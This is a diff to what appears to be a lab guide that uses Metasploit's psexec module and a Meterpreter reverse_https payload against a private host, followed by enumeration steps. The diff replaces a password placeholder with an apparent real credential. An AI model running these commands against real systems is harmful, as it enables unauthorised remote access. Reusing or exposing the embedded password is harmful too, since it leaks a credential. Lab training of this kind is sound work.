@@ -533,7 +533,7 @@ search psexec
 use exploit/windows/smb/psexec
 set RHOSTS 10.0.17.50
 set SMBUSER champuser
-set SMBPASS <password>
+set SMBPASS Ch@mpl@1n!25
 ```
 6. Use a Meterpreter payload: `windows/x64/meterpreter/reverse\_https`:
 ```
@@ -551,7 +551,8 @@ show options
 exploit
 ```
 
-* Output Screenshot All put together:  
+* Output Screenshot All put together:
+
 9. Run getuid to confirm your user security context  
 10. Execute the following enumeration commands in Meterpreter and document each:  
     - ipconfig  
